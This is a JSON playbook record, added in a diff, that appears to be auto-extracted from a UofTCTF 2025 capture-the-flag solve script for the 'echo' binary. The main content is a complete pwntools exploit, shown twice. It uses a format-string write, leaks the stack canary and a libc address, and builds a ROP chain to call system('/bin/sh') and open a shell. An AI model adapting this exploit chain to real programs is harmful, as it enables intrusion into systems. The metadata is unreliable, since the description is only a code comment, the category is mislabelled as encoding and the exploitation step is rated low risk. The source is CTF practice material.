@@ -1,0 +1,154 @@
+{
+  "id": "uoftctf-uoftctf-2025-chals-public-e10755090575",
+  "technique_id": "TECH-FF18808652688E3B",
+  "name": "solve",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Uoftctf 2025 Chals Public",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "r = gdb.debug(\"./chall\", gdbscript=\"\"\"b *vuln+65\"\"\") # less than 1/16 chance for this to succeed for reasons",
+  "concept": "r = gdb.debug(\"./chall\", gdbscript=\"\"\"b *vuln+65\"\"\") # less than 1/16 chance for this to succeed for reasons",
+  "objective": "Use the documented solve script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "solve",
+    "miscellaneous"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "UofTCTF/uoftctf-2025-chals-public",
+    "url": "https://github.com/UofTCTF/uoftctf-2025-chals-public/blob/86cbd20dd46d8548862b448eb1730a1ee998cdb3/echo/solve/solve.py",
+    "author": "UofTCTF",
+    "license": "not stated",
+    "path": "echo/solve/solve.py",
+    "commit": "86cbd20dd46d8548862b448eb1730a1ee998cdb3",
+    "retrieved_at": "2026-11-27T06:46:01.641264+00:00",
+    "content_sha256": "f03dbc4f68abd3bb3fd6bcae4c72f4e63865fffaa0d3f4b44eafd767d80873dd",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5ae917bfcc609f33d27e50328be6593e18f4caf8604849fca73292934421d3ad",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/UofTCTF/uoftctf-2025-chals-public/blob/86cbd20dd46d8548862b448eb1730a1ee998cdb3/echo/solve/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/UofTCTF/uoftctf-2025-chals-public/blob/86cbd20dd46d8548862b448eb1730a1ee998cdb3/echo/solve/solve.py"
+  ],
+  "source_repository": "UofTCTF/uoftctf-2025-chals-public",
+  "author": "UofTCTF",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T06:46:01.641284+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "solve",
+      "miscellaneous"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "r = gdb.debug(\"./chall\", gdbscript=\"\"\"b *vuln+65\"\"\") # less than 1/16 chance for this to succeed for reasons",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solve",
+      "phase": "exploitation",
+      "title": "solve",
+      "action": "Run the documented solve script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n#r = gdb.debug(\"./chall\", gdbscript=\"\"\"b *vuln+65\"\"\")\ncontext.binary = exe = ELF(\"./chall\")\ncontext.log_level = \"error\"\nlibc = ELF(\"./libc.so.6\")\n\nagain = True\nwhile again:\n    try:\n        r = process(\"./chall_patched\")\n        r.send(b'%21064cz%9$hn'.ljust(17, b'\\0')+b'\\x18\\x80')\n        r.send(b'got the thing')\n        r.recvuntil(b'z')\n        got = r.recv()\n        # less than 1/16 chance for this to succeed for reasons\n        if b'got the thing' in got:\n            print('got')\n            again = False\n            r.send(b'aa')\n            r.recvuntil(b'aa')\n            canary = b'\\0' + r.recv(7)\n            r.recv()\n            print(f\"{canary.hex() = }\")\n            r.send(f'%{37}$p'.encode()+b'\\0')\n            libc.address = int(r.recv(), 16) - libc.symbols['__libc_start_call_main'] - 122\n            print(f\"{hex(libc.address) = }\")\n\n            rop = ROP(libc)\n            rop.raw(rop.find_gadget(['ret']))\n            rop.system(next(libc.search(b'/bin/sh')))\n\n            r.send(b'a' + canary + b'a'*8 + rop.chain())\n            r.interactive()\n    except KeyboardInterrupt:\n        exit() \n    except:\n        r.close()\n        pass",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "r = gdb.debug(\"./chall\", gdbscript=\"\"\"b *vuln+65\"\"\") # less than 1/16 chance for this to succeed for reasons",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solve",
+      "phase": "exploitation",
+      "title": "solve",
+      "action": "Run the documented solve script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n#r = gdb.debug(\"./chall\", gdbscript=\"\"\"b *vuln+65\"\"\")\ncontext.binary = exe = ELF(\"./chall\")\ncontext.log_level = \"error\"\nlibc = ELF(\"./libc.so.6\")\n\nagain = True\nwhile again:\n    try:\n        r = process(\"./chall_patched\")\n        r.send(b'%21064cz%9$hn'.ljust(17, b'\\0')+b'\\x18\\x80')\n        r.send(b'got the thing')\n        r.recvuntil(b'z')\n        got = r.recv()\n        # less than 1/16 chance for this to succeed for reasons\n        if b'got the thing' in got:\n            print('got')\n            again = False\n            r.send(b'aa')\n            r.recvuntil(b'aa')\n            canary = b'\\0' + r.recv(7)\n            r.recv()\n            print(f\"{canary.hex() = }\")\n            r.send(f'%{37}$p'.encode()+b'\\0')\n            libc.address = int(r.recv(), 16) - libc.symbols['__libc_start_call_main'] - 122\n            print(f\"{hex(libc.address) = }\")\n\n            rop = ROP(libc)\n            rop.raw(rop.find_gadget(['ret']))\n            rop.system(next(libc.search(b'/bin/sh')))\n\n            r.send(b'a' + canary + b'a'*8 + rop.chain())\n            r.interactive()\n    except KeyboardInterrupt:\n        exit() \n    except:\n        r.close()\n        pass",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools",
+    "gdb"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T06:46:02.967619+00:00",
+  "updated_at": "2026-11-27T06:46:02.967642+00:00"
+}
